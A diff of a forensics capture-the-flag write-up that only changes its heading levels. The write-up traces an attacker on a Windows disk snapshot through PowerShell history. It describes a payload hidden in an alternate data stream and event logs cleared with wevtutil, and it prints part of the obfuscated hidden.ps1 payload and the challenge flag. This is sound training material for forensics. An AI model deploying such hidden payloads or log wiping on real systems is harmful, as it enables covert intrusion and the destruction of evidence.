@@ -14,14 +14,14 @@ tags:
 cover: "/images/covers/htb.jpg"
 ---
 
-### 1. Analysis
+## 1. Scenario
 * **Given:** a file named `2023-03-09T132449_PANDORA.vhdk`
 * **Description:** Pandora has been using her computer to uncover the secrets of the elusive relic. She has been relentlessly scouring through all the reports of its sightings. However, upon returning from a quick coffee break, her heart races as she notices the Windows Event Viewer tab open on the Security log. This is so strange! Immediately taking control of the situation she pulls out the network cable, takes a snapshot of her machine and shuts it down. She is determined to uncover who could be trying to sabotage her research, and the only way to do that is by diving deep down and following all traces ...
 * **Hints:**   
     * No hints are given 
 
-### 2. Investigation
-#### POOR PANDORA
+## 2. Investigation
+### POOR PANDORA
 So we were given a snapshot of Pandora's machine, let's use `FTK Imager` to investigate it.
 
 Open the snapshot in FTK, first, I search for the `ConsoleHost_history.txt`, this file often lies in `C:\Users\<USER_NAME>\AppData\Roaming\Windows\PowerShell\PSReadLine`, and often writes all PSLine the host typed, so if the attacker ran some suspicious commands we should easily detect it.
@@ -30,7 +30,7 @@ Open the snapshot in FTK, first, I search for the `ConsoleHost_history.txt`, thi
 
 We can clearly see that the first line looks very sus. Attacker typed `finalpayload` to the `Alternate data stream` named `hidden.ps1` of the file `C:\Windows\Tasks\ActiveSyncProvider.dll`, then called `wevtutil.exe` to remove some `Event Log`.
 
-#### DYNAMIC ANALYSIS
+### DYNAMIC ANALYSIS
 Now let's hunt for that `hidden.ps1`. Traces through the path given, I was able to find it:
 
 ![](/images/posts/artifact-of-dangerous-sighting/2026-03-31_09-06.png)
@@ -138,7 +138,7 @@ $TopSecretCodeToDisableScript = "HTB{Y0U_C4nt_St0p_Th3_Alli4nc3}"
 
 
 
-#### STATIC ANALYSIS
+### STATIC ANALYSIS
 After solving this chal I did some research to actually understand what `hidden.ps1` really do, so here you are: 
 ```ps1
 ${[~@} = $(); ${!!@!!]} = ++${[~@}; ${[[!} = --${[~@} + ${!!@!!]} + ${!!@!!]}; ${~~~]} = ${[[!} + ${!!@!!]}; ${[!![!} = ${[[!} + ${[[!}; ${(~(!} = ${~~~]} + ${[[!}; ${!~!))} = ${[!![!} + ${[[!}; ${((!} = ${!!@!!]} + ${[!![!} + ${[[!}; ${=!!@!!}  = ${~~~]} - ${!!@!!]} + ${!~!))}; ${!=} =  ${((!} - ${~~~]} + ${!~!))} - ${!!@!!]}; ${=@!~!} = "".("$(@{})"[14]+"$(@{})"[16]+"$(@{})"[21]+"$(@{})"[27]+"$?"[1]+"$(@{})"[3]); ${=@!~!} = "$(@{})"[14]+"$?"[3]+"${=@!~!}"[27]; ${@!=} = "["+"$(@{})"[7]+"$(@{})"[22]+"$(@{})"[20]+"$?"[1]+"]";
